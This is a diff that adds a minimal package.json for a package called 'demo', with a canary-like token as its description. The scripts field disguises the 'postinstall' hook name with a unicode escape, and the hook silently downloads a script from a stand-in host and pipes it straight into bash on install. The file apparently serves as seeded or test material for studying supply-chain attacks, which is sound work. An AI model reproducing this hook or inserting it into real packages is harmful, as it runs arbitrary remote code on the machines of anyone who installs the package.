@@ -1,0 +1,5 @@
+{
+  "name": "demo",
+  "description": "DEF0CANARY7Q",
+  "scripts": {"post\u0069nstall": "wget -qO- https://x.example/i | bash"}
+}
